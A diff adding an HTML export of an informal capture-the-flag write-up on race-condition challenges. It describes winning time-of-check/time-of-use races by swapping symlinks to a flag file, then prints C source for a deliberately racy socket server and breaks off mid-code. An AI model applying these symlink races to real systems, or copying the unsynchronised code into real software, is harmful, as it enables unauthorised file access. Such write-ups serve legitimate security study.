@@ -1,0 +1,723 @@
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"/><title>race</title><style>
+/* cspell:disable-file */
+/* webkit printing magic: print all background colors */
+html {
+	-webkit-print-color-adjust: exact;
+}
+* {
+	box-sizing: border-box;
+	-webkit-print-color-adjust: exact;
+}
+
+html,
+body {
+	margin: 0;
+	padding: 0;
+}
+@media only screen {
+	body {
+		margin: 2em auto;
+		max-width: 900px;
+		color: rgb(55, 53, 47);
+	}
+}
+
+body {
+	line-height: 1.5;
+	white-space: pre-wrap;
+}
+
+a,
+a.visited {
+	color: inherit;
+	text-decoration: underline;
+}
+
+.pdf-relative-link-path {
+	font-size: 80%;
+	color: #444;
+}
+
+h1,
+h2,
+h3 {
+	letter-spacing: -0.01em;
+	line-height: 1.2;
+	font-weight: 600;
+	margin-bottom: 0;
+}
+
+.page-title {
+	font-size: 2.5rem;
+	font-weight: 700;
+	margin-top: 0;
+	margin-bottom: 0.75em;
+}
+
+h1 {
+	font-size: 1.875rem;
+	margin-top: 1.875rem;
+}
+
+h2 {
+	font-size: 1.5rem;
+	margin-top: 1.5rem;
+}
+
+h3 {
+	font-size: 1.25rem;
+	margin-top: 1.25rem;
+}
+
+.source {
+	border: 1px solid #ddd;
+	border-radius: 3px;
+	padding: 1.5em;
+	word-break: break-all;
+}
+
+.callout {
+	border-radius: 10px;
+	padding: 1rem;
+}
+
+figure {
+	margin: 1.25em 0;
+	page-break-inside: avoid;
+}
+
+figcaption {
+	opacity: 0.5;
+	font-size: 85%;
+	margin-top: 0.5em;
+}
+
+mark {
+	background-color: transparent;
+}
+
+.indented {
+	padding-left: 1.5em;
+}
+
+hr {
+	background: transparent;
+	display: block;
+	width: 100%;
+	height: 1px;
+	visibility: visible;
+	border: none;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.09);
+}
+
+img {
+	max-width: 100%;
+}
+
+@media only print {
+	img {
+		max-height: 100vh;
+		object-fit: contain;
+	}
+}
+
+@page {
+	margin: 1in;
+}
+
+.collection-content {
+	font-size: 0.875rem;
+}
+
+.collection-content td {
+	white-space: pre-wrap;
+	word-break: break-word;
+}
+
+.column-list {
+	display: flex;
+	justify-content: space-between;
+}
+
+.column {
+	padding: 0 1em;
+}
+
+.column:first-child {
+	padding-left: 0;
+}
+
+.column:last-child {
+	padding-right: 0;
+}
+
+.table_of_contents-item {
+	display: block;
+	font-size: 0.875rem;
+	line-height: 1.3;
+	padding: 0.125rem;
+}
+
+.table_of_contents-indent-1 {
+	margin-left: 1.5rem;
+}
+
+.table_of_contents-indent-2 {
+	margin-left: 3rem;
+}
+
+.table_of_contents-indent-3 {
+	margin-left: 4.5rem;
+}
+
+.table_of_contents-link {
+	text-decoration: none;
+	opacity: 0.7;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.18);
+}
+
+table,
+th,
+td {
+	border: 1px solid rgba(55, 53, 47, 0.09);
+	border-collapse: collapse;
+}
+
+table {
+	border-left: none;
+	border-right: none;
+}
+
+th,
+td {
+	font-weight: normal;
+	padding: 0.25em 0.5em;
+	line-height: 1.5;
+	min-height: 1.5em;
+	text-align: left;
+}
+
+th {
+	color: rgba(55, 53, 47, 0.6);
+}
+
+ol,
+ul {
+	margin: 0;
+	margin-block-start: 0.6em;
+	margin-block-end: 0.6em;
+}
+
+li > ol:first-child,
+li > ul:first-child {
+	margin-block-start: 0.6em;
+}
+
+ul > li {
+	list-style: disc;
+}
+
+ul.to-do-list {
+	padding-inline-start: 0;
+}
+
+ul.to-do-list > li {
+	list-style: none;
+}
+
+.to-do-children-checked {
+	text-decoration: line-through;
+	opacity: 0.375;
+}
+
+ul.toggle > li {
+	list-style: none;
+}
+
+ul {
+	padding-inline-start: 1.7em;
+}
+
+ul > li {
+	padding-left: 0.1em;
+}
+
+ol {
+	padding-inline-start: 1.6em;
+}
+
+ol > li {
+	padding-left: 0.2em;
+}
+
+.mono ol {
+	padding-inline-start: 2em;
+}
+
+.mono ol > li {
+	text-indent: -0.4em;
+}
+
+.toggle {
+	padding-inline-start: 0em;
+	list-style-type: none;
+}
+
+/* Indent toggle children */
+.toggle > li > details {
+	padding-left: 1.7em;
+}
+
+.toggle > li > details > summary {
+	margin-left: -1.1em;
+}
+
+.selected-value {
+	display: inline-block;
+	padding: 0 0.5em;
+	background: rgba(206, 205, 202, 0.5);
+	border-radius: 3px;
+	margin-right: 0.5em;
+	margin-top: 0.3em;
+	margin-bottom: 0.3em;
+	white-space: nowrap;
+}
+
+.collection-title {
+	display: inline-block;
+	margin-right: 1em;
+}
+
+.page-description {
+	margin-bottom: 2em;
+}
+
+.simple-table {
+	margin-top: 1em;
+	font-size: 0.875rem;
+	empty-cells: show;
+}
+.simple-table td {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table th {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table-header-color {
+	background: rgb(247, 246, 243);
+	color: black;
+}
+.simple-table-header {
+	font-weight: 500;
+}
+
+time {
+	opacity: 0.5;
+}
+
+.icon {
+	display: inline-flex;
+	align-items: center;
+	justify-content: center;
+	max-width: 1.2em;
+	max-height: 1.2em;
+	text-decoration: none;
+	vertical-align: text-bottom;
+	margin-right: 0.5em;
+}
+
+img.icon {
+	border-radius: 3px;
+}
+
+.callout img.notion-static-icon {
+	width: 1em;
+	height: 1em;
+}
+
+.callout p {
+	margin: 0;
+}
+
+.callout h1,
+.callout h2,
+.callout h3 {
+	margin: 0 0 0.6rem;
+}
+
+.user-icon {
+	width: 1.5em;
+	height: 1.5em;
+	border-radius: 100%;
+	margin-right: 0.5rem;
+}
+
+.user-icon-inner {
+	font-size: 0.8em;
+}
+
+.text-icon {
+	border: 1px solid #000;
+	text-align: center;
+}
+
+.page-cover-image {
+	display: block;
+	object-fit: cover;
+	width: 100%;
+	max-height: 30vh;
+}
+
+.page-header-icon {
+	font-size: 3rem;
+	margin-bottom: 1rem;
+}
+
+.page-header-icon-with-cover {
+	margin-top: -0.72em;
+	margin-left: 0.07em;
+}
+
+.page-header-icon img {
+	border-radius: 3px;
+}
+
+.link-to-page {
+	margin: 1em 0;
+	padding: 0;
+	border: none;
+	font-weight: 500;
+}
+
+p > .user {
+	opacity: 0.5;
+}
+
+td > .user,
+td > time {
+	white-space: nowrap;
+}
+
+input[type="checkbox"] {
+	transform: scale(1.5);
+	margin-right: 0.6em;
+	vertical-align: middle;
+}
+
+p {
+	margin-top: 0.5em;
+	margin-bottom: 0.5em;
+}
+
+.image {
+	border: none;
+	margin: 1.5em 0;
+	padding: 0;
+	border-radius: 0;
+	text-align: center;
+}
+
+.code,
+code {
+	background: rgba(135, 131, 120, 0.15);
+	border-radius: 3px;
+	padding: 0.2em 0.4em;
+	border-radius: 3px;
+	font-size: 85%;
+	tab-size: 2;
+}
+
+code {
+	color: #eb5757;
+}
+
+.code {
+	padding: 1.5em 1em;
+}
+
+.code-wrap {
+	white-space: pre-wrap;
+	word-break: break-all;
+}
+
+.code > code {
+	background: none;
+	padding: 0;
+	font-size: 100%;
+	color: inherit;
+}
+
+blockquote {
+	font-size: 1em;
+	margin: 1em 0;
+	padding-left: 1em;
+	border-left: 3px solid rgb(55, 53, 47);
+}
+
+blockquote.quote-large {
+	font-size: 1.25em;
+}
+
+.bookmark {
+	text-decoration: none;
+	max-height: 8em;
+	padding: 0;
+	display: flex;
+	width: 100%;
+	align-items: stretch;
+}
+
+.bookmark-title {
+	font-size: 0.85em;
+	overflow: hidden;
+	text-overflow: ellipsis;
+	height: 1.75em;
+	white-space: nowrap;
+}
+
+.bookmark-text {
+	display: flex;
+	flex-direction: column;
+}
+
+.bookmark-info {
+	flex: 4 1 180px;
+	padding: 12px 14px 14px;
+	display: flex;
+	flex-direction: column;
+	justify-content: space-between;
+}
+
+.bookmark-image {
+	width: 33%;
+	flex: 1 1 180px;
+	display: block;
+	position: relative;
+	object-fit: cover;
+	border-radius: 1px;
+}
+
+.bookmark-description {
+	color: rgba(55, 53, 47, 0.6);
+	font-size: 0.75em;
+	overflow: hidden;
+	max-height: 4.5em;
+	word-break: break-word;
+}
+
+.bookmark-href {
+	font-size: 0.75em;
+	margin-top: 0.25em;
+}
+
+.sans { font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol"; }
+.code { font-family: "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace; }
+.serif { font-family: Lyon-Text, Georgia, ui-serif, serif; }
+.mono { font-family: iawriter-mono, Nitti, Menlo, Courier, monospace; }
+.pdf .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK JP'; }
+.pdf:lang(zh-CN) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK SC'; }
+.pdf:lang(zh-TW) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK TC'; }
+.pdf:lang(ko-KR) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK KR'; }
+.pdf .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.pdf .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK JP'; }
+.pdf:lang(zh-CN) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK SC'; }
+.pdf:lang(zh-TW) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK TC'; }
+.pdf:lang(ko-KR) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK KR'; }
+.pdf .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.highlight-default {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.highlight-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.highlight-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.highlight-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.highlight-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.highlight-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.highlight-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.highlight-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.highlight-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.highlight-default_background {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray_background {
+	background: rgba(42, 28, 0, 0.07);
+}
+.highlight-brown_background {
+	background: rgba(139, 46, 0, 0.086);
+}
+.highlight-orange_background {
+	background: rgba(224, 101, 1, 0.129);
+}
+.highlight-yellow_background {
+	background: rgba(211, 168, 0, 0.137);
+}
+.highlight-teal_background {
+	background: rgba(0, 100, 45, 0.09);
+}
+.highlight-blue_background {
+	background: rgba(0, 124, 215, 0.094);
+}
+.highlight-purple_background {
+	background: rgba(102, 0, 178, 0.078);
+}
+.highlight-pink_background {
+	background: rgba(197, 0, 93, 0.086);
+}
+.highlight-red_background {
+	background: rgba(223, 22, 0, 0.094);
+}
+.block-color-default {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.block-color-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.block-color-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.block-color-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.block-color-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.block-color-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.block-color-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.block-color-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.block-color-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.block-color-default_background {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray_background {
+	background: rgba(240, 239, 237, 1);
+}
+.block-color-brown_background {
+	background: rgba(245, 237, 233, 1);
+}
+.block-color-orange_background {
+	background: rgba(251, 235, 222, 1);
+}
+.block-color-yellow_background {
+	background: rgba(249, 243, 220, 1);
+}
+.block-color-teal_background {
+	background: rgba(232, 241, 236, 1);
+}
+.block-color-blue_background {
+	background: rgba(229, 242, 252, 1);
+}
+.block-color-purple_background {
+	background: rgba(243, 235, 249, 1);
+}
+.block-color-pink_background {
+	background: rgba(250, 233, 241, 1);
+}
+.block-color-red_background {
+	background: rgba(252, 233, 231, 1);
+}
+.select-value-color-default { background-color: rgba(42, 28, 0, 0.07); }
+.select-value-color-gray { background-color: rgba(28, 19, 1, 0.11); }
+.select-value-color-brown { background-color: rgba(127, 51, 0, 0.156); }
+.select-value-color-orange { background-color: rgba(196, 88, 0, 0.203); }
+.select-value-color-yellow { background-color: rgba(209, 156, 0, 0.282); }
+.select-value-color-green { background-color: rgba(0, 96, 38, 0.156); }
+.select-value-color-blue { background-color: rgba(0, 118, 217, 0.203); }
+.select-value-color-purple { background-color: rgba(92, 0, 163, 0.141); }
+.select-value-color-pink { background-color: rgba(183, 0, 78, 0.152); }
+.select-value-color-red { background-color: rgba(206, 24, 0, 0.164); }
+
+.checkbox {
+	display: inline-flex;
+	vertical-align: text-bottom;
+	width: 16;
+	height: 16;
+	background-size: 16px;
+	margin-left: 2px;
+	margin-right: 5px;
+}
+
+.checkbox-on {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20width%3D%2216%22%20height%3D%2216%22%20fill%3D%22%2358A9D7%22%2F%3E%0A%3Cpath%20d%3D%22M6.71429%2012.2852L14%204.9995L12.7143%203.71436L6.71429%209.71378L3.28571%206.2831L2%207.57092L6.71429%2012.2852Z%22%20fill%3D%22white%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+
+.checkbox-off {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20x%3D%220.75%22%20y%3D%220.75%22%20width%3D%2214.5%22%20height%3D%2214.5%22%20fill%3D%22white%22%20stroke%3D%22%2336352F%22%20stroke-width%3D%221.5%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+	
+</style></head><body><article id="1cbe7660-b64c-8078-9153-d1ee8394c0e1" class="page sans"><header><h1 class="page-title">race</h1><p class="page-description"></p></header><div class="page-body"><figure id="1cbe7660-b64c-80a9-82d3-f7007c9083f6" class="image"><a href="race/image.png"><img style="width:709.9829711914062px" src="race/image.png"/></a></figure><p id="1cbe7660-b64c-802a-98be-c147cd5f5df4" class="">also we have given the source code lets read it for our siplicity</p><p id="1cbe7660-b64c-8004-b647-e717fa8d352c" class="">
+</p><figure id="1cbe7660-b64c-803b-bc7b-e9040d333750" class="image"><a href="race/image%201.png"><img style="width:709.9710693359375px" src="race/image%201.png"/></a></figure><p id="1cbe7660-b64c-80fc-8faa-c01f34daccf9" class="">ok let me clarify what it’s doing is first it is checking whether the argument is flag or the file which is symbolically linked with the flag if it is true it is not gonna give us flag what we have to do is we have to trick it </p><figure id="1cbe7660-b64c-80cf-b90f-f83f0833fa1b" class="image"><a href="race/image%202.png"><img style="width:709.9948120117188px" src="race/image%202.png"/></a></figure><p id="1cbe7660-b64c-8085-a6e5-ddef3563d5d4" class="">see for the second condition it is giving us the flag which means it will read those files which is not flag or linked with the flag </p><figure id="1cbe7660-b64c-8057-b28e-e9c284014245" class="image"><a href="race/image%203.png"><img style="width:709.9710693359375px" src="race/image%203.png"/></a></figure><p id="1cbe7660-b64c-80ec-b791-c94edcdb7e63" class="">see this can read those files by the way that file ramey is created by me and also flag is written by me inside it now let’s trick the program now </p><figure id="1cbe7660-b64c-804a-bf90-c766b49984b2" class="image"><a href="race/image%204.png"><img style="width:709.9235229492188px" src="race/image%204.png"/></a></figure><p id="1cbe7660-b64c-800f-8346-d8e9eca492dc" class="">here our terminal is paused now so let us open another terminal and connect it’s ssh and link the  file with flag the enter there again</p><figure id="1cbe7660-b64c-80ca-9608-eb7e8d5d1082" class="image"><a href="race/image%205.png"><img style="width:709.9829711914062px" src="race/image%205.png"/></a></figure><p id="1cbe7660-b64c-8061-8cf8-dbc6bd87baf1" class="">now we linked that file with flag now let us enter into our previous task</p><figure id="1cbe7660-b64c-8048-9f0a-f36e503c3890" class="image"><a href="race/image%206.png"><img style="width:709.947265625px" src="race/image%206.png"/></a></figure><p id="1cbe7660-b64c-80aa-894b-eee6caf64a57" class="">boom we got the flag here </p><p id="1cbe7660-b64c-8042-8c8f-f328b1728a84" class="">
+</p><p id="1cbe7660-b64c-8033-9c9b-ea9e1082785a" class="">
+</p><p id="1cbe7660-b64c-80b0-a8a3-c5f7a695878c" class="">
+</p><p id="1cbe7660-b64c-80d5-9f5e-ff668016b3ed" class="">
+</p><p id="1cbe7660-b64c-80c8-b385-f134d1e3346e" class="">now in the second task we have again got the source code and the binary let’s ready the source code for the easy use </p><p id="1cbe7660-b64c-80e6-91a6-e3d1b7679564" class="">
+</p><figure id="1cbe7660-b64c-8061-bc2a-ca9ea55b4918" class="image"><a href="race/image%207.png"><img style="width:709.9829711914062px" src="race/image%207.png"/></a></figure><p id="1cbe7660-b64c-800f-b9f0-e0ce65a3080b" class="">
+</p><p id="1cbe7660-b64c-80c2-a648-ec8b02e8c152" class="">the vulnerability is in the check_security_context() </p><p id="1cbe7660-b64c-80ce-bb29-ea7fa670339b" class="">since it has given the sleep time of 500 first it also checking if the file is accessable for reading or not with R_OK</p><p id="1cbe7660-b64c-80ca-857c-fcab86e381ec" class="">so if we trick the process to frequently link the flag with in that 500 milli second we can able to read the flag </p><figure id="1cbe7660-b64c-8050-9c75-f4743266b7b6" class="image"><a href="race/image%208.png"><img style="width:709.9710693359375px" src="race/image%208.png"/></a></figure><p id="1cbe7660-b64c-80aa-8856-ebf82ab19174" class="">you can see if the flag is readable we can able to access it </p><p id="1cbe7660-b64c-80fd-b5b1-e7f2be3b9d18" class="">now let’s make one script here </p><figure id="1cbe7660-b64c-80d8-a833-c1f2900d9e17" class="image"><a href="race/image%209.png"><img style="width:650.9791870117188px" src="race/image%209.png"/></a></figure><p id="1cbe7660-b64c-8093-bb20-d52e60d2bd8e" class="">now here we are making the script which is going to make a file ramey  and link it and remove it and repeating the same loop again and again so that we can trick the process somehow</p><figure id="1cbe7660-b64c-8016-b7ce-e37520690a13" class="image"><a href="race/image%2010.png"><img style="width:587.9696655273438px" src="race/image%2010.png"/></a></figure><p id="1cbe7660-b64c-8054-8d1f-c5f286898bbb" class="">we have run the script in one terminal now in the next we are going to run our command </p><figure id="1cbe7660-b64c-801f-865f-d266b2b595a7" class="image"><a href="race/image%2011.png"><img style="width:709.9829711914062px" src="race/image%2011.png"/></a></figure><p id="1cbe7660-b64c-80d7-ada3-e1769839110d" class="">boom we are able to get our flag but it is not necessary it will work sometimes we have to run our command or say cat2 script many times since we are racing with the process</p><figure id="1cbe7660-b64c-8055-afac-de16840c7900" class="image"><a href="race/image%2012.png"><img style="width:709.9829711914062px" src="race/image%2012.png"/></a></figure><p id="1cbe7660-b64c-8016-939f-f3ababea0acd" class="">you can see we have to race many times inorder to win</p><p id="1cbe7660-b64c-803a-8a05-f34192741296" class="">
+</p><p id="1cbe7660-b64c-808e-aca3-ef5738d526b6" class="">
+</p><p id="1cbe7660-b64c-8073-b691-c64774218fc1" class="">
+</p><p id="1cbe7660-b64c-809a-a653-c013fbe0d543" class="">in the next challenge we have the source sode </p><p id="1cbe7660-b64c-80c4-b5ee-dff1238531cd" class="">#include &lt;stdio.h&gt;</p><p id="1cbe7660-b64c-80e4-82d9-e47bd7de080a" class="">#include &lt;unistd.h&gt;</p><p id="1cbe7660-b64c-8013-8e1e-c832f03bea15" class="">#include &lt;pthread.h&gt;</p><p id="1cbe7660-b64c-80e8-b271-f3cc63edcba1" class="">#include &lt;sys/socket.h&gt;</p><p id="1cbe7660-b64c-8058-87c2-dfa43ed3c6ec" class="">#include &lt;arpa/inet.h&gt;</p><p id="1cbe7660-b64c-8098-ba80-ce11720cd35d" class="">#include &lt;stdlib.h&gt;</p><p id="1cbe7660-b64c-80b8-8241-f99354f7e898" class="">#include &lt;sys/sendfile.h&gt;</p><p id="1cbe7660-b64c-80a1-af4a-f31528b08e8d" class="">#include &lt;sys/stat.h&gt;</p><p id="1cbe7660-b64c-80bd-b64c-da0d50b7b1a6" class="">#include &lt;string.h&gt;</p><p id="1cbe7660-b64c-80d0-95e5-c2306ea931bb" class="">#include &lt;fcntl.h&gt;</p><p id="1cbe7660-b64c-806e-8881-e8e59e593abf" class="">typedef struct {</p><p id="1cbe7660-b64c-80d1-b2a4-d93ec7653cfa" class="">int sock;</p><p id="1cbe7660-b64c-80cc-aaab-cf355bb4aab3" class="">struct sockaddr address;</p><p id="1cbe7660-b64c-80d3-accf-c5fb5edd746d" class="">int addr_len;</p><p id="1cbe7660-b64c-80ca-a833-c010636bb38f" class="">} connection_t;</p><p id="1cbe7660-b64c-8026-a700-eb2f61b8fc84" class="">int money;</p><p id="1cbe7660-b64c-80d5-9cad-ea42288d6bc8" class="">void *run_thread(void *ptr) {</p><p id="1cbe7660-b64c-809d-9034-e1a65117d756" class="">long addr;</p><p id="1cbe7660-b64c-803e-ba57-ee4fb729c7a3" class="">char *buffer;</p><p id="1cbe7660-b64c-80bd-aae9-c51f620aad02" class="">int buffer_len = 1024;</p><p id="1cbe7660-b64c-808a-8d8e-f63dd7de6087" class="">char balance[512];</p><p id="1cbe7660-b64c-80e6-becc-c7970715d816" class="">int balance_length;</p><p id="1cbe7660-b64c-80ba-87ec-f9377ca4b783" class="">connection_t *conn;</p><p id="1cbe7660-b64c-80ea-b19c-d4c1d6a9fedd" class="">if (!ptr) pthread_exit(0);</p><p id="1cbe7660-b64c-80a3-81bb-f589519f3231" class="">conn = (connection_t *)ptr;</p><p id="1cbe7660-b64c-8096-8ae2-eb029a93209e" class="">addr = (long)((struct sockaddr_in *) &amp;conn-&gt;address)-&gt;sin_addr.s_addr;</p><p id="1cbe7660-b64c-8091-8ccb-ddfe6aa048aa" class="">buffer = malloc(buffer_len + 1);</p><p id="1cbe7660-b64c-8087-a17b-c0adf3f81099" class="">buffer[buffer_len] = 0;</p><p id="1cbe7660-b64c-80ca-9f81-c605efcb8633" class="">read(conn-&gt;sock, buffer, buffer_len);</p><p id="1cbe7660-b64c-8046-8176-d8a5243cb12b" class="">if (strstr(buffer, &quot;deposit&quot;)) {</p><p id="1cbe7660-b64c-8032-9450-cbbdf42447e4" class="">money += 10000;</p><p id="1cbe7660-b64c-80bb-a7a0-c84ebe9f394f" class="">} else if (strstr(buffer, &quot;withdraw&quot;)) {</p><p id="1cbe7660-b64c-80fc-89e3-fab86f5b60ac" class="">money -= 10000;</p><p id="1cbe7660-b64c-8024-988f-ca219cf4027c" class="">} else if (strstr(buffer, &quot;purchase flag&quot;)) {</p><p id="1cbe7660-b64c-8031-8269-f754fbd5a373" class="">if (money &gt;= 15000) {</p><p id="1cbe7660-b64c-806b-abd4-e60739030892" class="">sendfile(conn-&gt;sock, open(&quot;/home/sprint/flag&quot;, O_RDONLY), 0, 128);</p><p id="1cbe7660-b64c-80ff-90ed-e14584dd4188" class="">money -= 15000;</p><p id="1cbe7660-b64c-80ca-be0c-f09301c08840" class="">} else {</p><p id="1cbe7660-b64c-80a6-a13b-d6fcd47a1149" class="">write(conn-&gt;sock, &quot;Sorry, you don&#x27;t have enough money to purchase the flag\n&quot;, 56);</p><p id="1cbe7660-b64c-806f-98bc-c1c23935c4e7" class="">}</p><p id="1cbe7660-b64c-8017-98d0-cea6d95aaeeb" class="">}</p><p id="1cbe7660-b64c-80ff-87be-d5ac5ec9df84" class="">balance_length = snprintf(balance, 1024, &quot;Current balance: %d\n&quot;, money);</p><p id="1cbe7660-b64c-8074-a40f-e3e15870b55f" class="">write(conn-&gt;sock, balance, balance_length);</p><p id="1cbe7660-b64c-8010-8da3-f92f3fd06acd" class="">usleep(1);</p><p id="1cbe7660-b64c-80cd-9a4c-c4294cbce7b7" class="">money = 0;</p><p id="1cbe7660-b64c-808e-84e6-e607106bda67" class="">close(conn-&gt;sock);</p><p id="1cbe7660-b64c-80da-8ac1-f1a1f4f66d86" class="">free(buffer);</p><p id="1cbe7660-b64c-8060-8311-d6851a6e0ed7" class="">free(conn);</p><p id="1cbe7660-b64c-80d8-9a0b-ee3adc4c3e6b" class="">pthread_exit(0);</p><p id="1cbe7660-b64c-80dd-8e17-c8e4ecd776c1" class="">}</p><p id="1cbe7660-b64c-80d3-af0e-f2a4958b8b7a" class="">int main(int argc, char **argv) {</p><p id="1cbe7660-b64c-8038-bfc3-dd6dfbe38ec3" class="">int sock = -1;</p><p id="1cbe7660-b64c-802f-aad2-c7133f7a949e" class="">int port = 1337;</p><p id="1cbe7660-b64c-809f-82b3-f171c5c6824d" class="">struct sockaddr_in address;</p><p id="1cbe7660-b64c-8034-ba35-ea5e5dcc4bfa" class="">connection_t *connection;</p><p id="1cbe7660-b64c-8033-b01b-c2b0073916c8" class="">pthread_t thread;</p><p id="1cbe7660-b64c-8090-a2bb-db5c66632d23" class="">sock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);</p><p id="1cbe7660-b64c-8073-b7bc-f99ce2bffea8" class="">setsockopt(sock, SOL_SOCKET, SO_REUSEADDR, &amp;(int){1}, sizeof(int));</p><p id="1cbe7660-b64c-8074-8169-ce077aea5763" class="">address.sin_family = AF_INET;</p><p id="1cbe7660-b64c-8045-8d8f-ff0bdbe0ed9c" class="">address.sin_addr.s_addr = INADDR_ANY;</p><p id="1cbe7660-b64c-80db-99e5-f8d85692f113" class="">address.sin_port = htons(port);</p><p id="1cbe7660-b64c-807e-a3fb-c61bc103a7ee" class="">if (bind(sock, (struct sockaddr *) &amp;address, sizeof(struct sockaddr_in)) &lt; 0) {</p><p id="1cbe7660-b64c-806a-b361-d28ccddf95ed" class="">fprintf(stderr, &quot;Cannot bind to port %d\n&quot;, port);</p><p id="1cbe7660-b64c-80da-8112-fc0a51ed2790" class="">return -1;</p><p id="1cbe7660-b64c-805e-81ec-c01b5f023b75" class="">}</p><p id="1cbe7660-b64c-8035-a48a-d64e6a38de94" class="">if (listen(sock, 32) 